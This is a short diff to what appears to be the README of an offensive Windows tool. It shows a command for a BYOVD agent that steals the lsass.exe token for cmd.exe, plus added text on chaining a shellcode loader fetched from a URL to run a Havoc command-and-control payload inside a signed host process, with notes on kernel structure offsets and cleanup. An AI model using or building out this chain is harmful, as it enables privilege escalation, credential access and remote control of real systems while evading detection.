@@ -68,6 +68,11 @@ cleanup path and the driver file is scheduled for deletion on reboot.
 python.exe stage1\byovd_agent.py <driver_url_or_local_path> --target cmd.exe --source lsass.exe
 ```
 
+Combined chain: add `--havoc-url <shellcode_url>` to load
+`loader/load_payload.x64.o` after the BYOVD token swap. The agent cleans up
+the service/driver file and then holds the signed host process alive for the
+Havoc payload thread.
+
 The BOF accepts EPROCESS offsets at runtime (`i:<links> i:<token> i:<image>`),
 and `byovd_agent.py` selects a build profile automatically (validated for
 Windows 10 22H2 build 19045) or accepts `--offsets links,token,image` for other
